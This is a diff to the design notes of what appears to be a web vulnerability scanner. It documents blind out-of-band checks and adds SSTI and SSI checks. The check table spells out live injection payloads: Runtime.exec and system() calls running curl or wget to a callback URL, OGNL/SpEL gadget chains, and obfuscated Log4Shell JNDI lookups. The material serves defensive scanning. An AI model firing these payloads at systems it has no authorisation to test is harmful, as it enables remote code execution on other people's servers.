@@ -5,9 +5,11 @@ bugs (SSRF, blind XXE, blind command injection, Log4Shell-style JNDI, language
 code injection) never change the response body. The only reliable proof is a
 callback to a listener we control. Phase 3 adds that listener, the payload
 algebra around it, the first four blind checks, and late correlation into the
-report; Phase 4c extends the corpus to five runtime code-injection checks and
+report; Phase 4c extends the corpus to five runtime code-injection checks,
 Phase 4i adds OGNL/SpEL gadget-chain probes plus expanded JNDI lookup
-variants (see [`14-gadgets.md`](14-gadgets.md)).
+variants (see [`14-gadgets.md`](14-gadgets.md)), and Phase 5e adds SSTI
+template-execution and SSI directive OAST checks (see
+[`16-check-corpus.md`](16-check-corpus.md)).
 
 Data flow, one line:
 
@@ -88,7 +90,7 @@ still unreported is returned by `late_interactions()` after the active stage.
 
 ## 3. The checks (`vane-checks/src/blind_checks.rs`)
 
-All eleven are `CheckScope::Request`: they iterate `ctx.insertion_points`, send
+All thirteen are `CheckScope::Request`: they iterate `ctx.insertion_points`, send
 their probes, and wait once per request (not once per parameter).
 
 | Check | `id()` | typeIndex | Phase | Sink | Payload |
@@ -99,6 +101,8 @@ their probes, and wait once per request (not once per parameter).
 | Log4Shell-style | `log4shell.jndi` | 3146240 | A3 | `User-Agent`/`Referer`/`X-Forwarded-For` + all params | 7 lookups: `ldap`, `ldaps`, `rmi`, `dns`, `${lower:j}`, `${lower:l}${lower:d}ap`, `${env:VANE:-j}ndi` |
 | OGNL gadget chain | `ognl.gadget` | 1052448 | A3 | all non-path/non-body points (incl. headers) | `%{@java.net.InetAddress@getByName('<domain>')}`, `@java.lang.Runtime@getRuntime().exec('curl <url>')` and a chained variant, `${@java.net.InetAddress@...}` |
 | SpEL gadget chain | `spel.gadget` | 1052448 | A3 | all non-path/non-body points (incl. headers) | `${T(java.net.InetAddress).getByName('<domain>')}`, `${T(java.lang.Runtime).getRuntime().exec('curl <url>')}`, `#{T(java.net.InetAddress)...}`, `[[${T(java.lang.Runtime)...}]]`, `${new java.net.URL('<url>')...}` |
+| SSTI execution | `ssti.oast` | 1052800 | A3 | all non-path/non-body points (incl. headers) | 6 template-engine command templates (ERB `<%= system('curl <url>') %>`, Jinja2 cycler/`os.popen`, FreeMarker Execute, Velocity `$rt.exec`, Twig `filter('system')`, Mako `os.popen`) |
+| SSI injection | `ssi.oast` | 9000312 | A3 | all non-path/non-body points (incl. headers) | `<!--#exec cmd="curl <url>">`, single-quoted `curl`, `<!--#exec cmd="wget -qO- <url>">` |
 | PHP code injection | `codeinjection.php` | 1051648 | A3 | all non-path points | `<?php system('curl <callback>') ?>` and two function variants |
 | server-side JS injection | `codeinjection.node` | 1051904 | A3 | all non-path points | `require('child_process').exec('curl <callback>')` plus `process.mainModule` and constructor-chain variants |
 | Perl code injection | `codeinjection.perl` | 1052160 | A3 | all non-path points | `open(my $vane, '-\|', 'curl <callback>')`, `qx{...}`, `system(...)` |
@@ -164,6 +168,9 @@ fixture target and the scanner share one set of ports.
   OGNL/SpEL/JNDI fixtures trigger real DNS/HTTP callbacks for the A3 gadget
   checks; medium-tier scans report all three families and a light-tier scan
   sends none. See [`14-gadgets.md`](14-gadgets.md).
+- `vane-audit/tests/e2e_corpus.rs` + `examples/corpus-demo/`: live fixture SSTI
+  and SSI endpoints trigger real HTTP callbacks for `ssti.oast`/`ssi.oast`
+  (Phase 5e), plus direct coverage of the other new corpus checks.
 
 The e2e suite caught a real routing bug: `parse_request_head` split the request
 line on every space, so a payload containing a space (`;curl http://…`) was
